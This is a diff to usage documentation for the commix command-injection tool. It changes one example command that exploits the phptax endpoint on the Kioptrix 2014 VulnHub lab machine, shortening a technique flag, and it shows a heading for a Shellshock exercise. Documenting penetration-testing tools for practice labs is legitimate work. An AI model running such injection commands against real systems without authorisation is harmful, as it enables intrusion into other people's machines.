@@ -25,7 +25,7 @@
 
 #### 7. Exploiting [Kioptrix: 2014 (#5)] (https://www.vulnhub.com/entry/kioptrix-2014-5,62/) using custom user-agent and specified injection technique:
 
-`root@kali:~/commix# python commix.py --url="http://192.168.178.6:8080/phptax/drawimage.php?pfilez=INJECT_HERE&pdf=make" --user-agent="Mozilla/4.0 Mozilla4_browser" --technique="file-based" --root-dir="/"`
+`root@kali:~/commix# python commix.py --url="http://192.168.178.6:8080/phptax/drawimage.php?pfilez=INJECT_HERE&pdf=make" --user-agent="Mozilla/4.0 Mozilla4_browser" --technique="f" --root-dir="/"`
 
 #### 8. Exploiting [CVE-2014-6271/Shellshock] (https://pentesterlab.com/exercises/cve-2014-6271):
 
